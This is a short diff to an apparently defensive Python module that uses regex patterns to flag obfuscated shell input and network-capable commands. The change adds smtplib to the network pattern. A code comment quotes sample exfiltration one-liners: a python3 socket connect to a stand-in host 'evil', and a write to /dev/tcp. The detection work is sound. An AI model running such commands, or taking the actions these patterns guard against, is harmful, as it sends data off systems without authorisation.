@@ -49,7 +49,7 @@ _OPACO = re.compile(r'\$|`|base64|xxd|\\x[0-9a-f]{2}|printf', re.I)
 # capacidade de rede sem ser um cliente de rede reconhecido por _EXTERNAL
 # (verifier: `python3 -c "socket…connect(('evil',80))"`, `cat x > /dev/tcp/h/p`)
 _REDE = re.compile(r'/dev/(?:tcp|udp)/|\bsocket\b|urllib|\brequests\.|http\.client|httpx'
-                   r'|aiohttp|\bfetch\(|net/http|IO::Socket|Net::|\bopen-uri\b', re.I)
+                   r'|aiohttp|\bfetch\(|net/http|IO::Socket|Net::|\bopen-uri\b|smtplib', re.I)
 # destino implícito (remote/registry configurado): o pedido tem de nomear a
 # acção de saída, ou cada pacote que entra (código de terceiros que corre aqui)
 _SAIDA = re.compile(r'\b(?:git\s+push|(?:docker|podman|buildah)\s+(?:image\s+)?push'
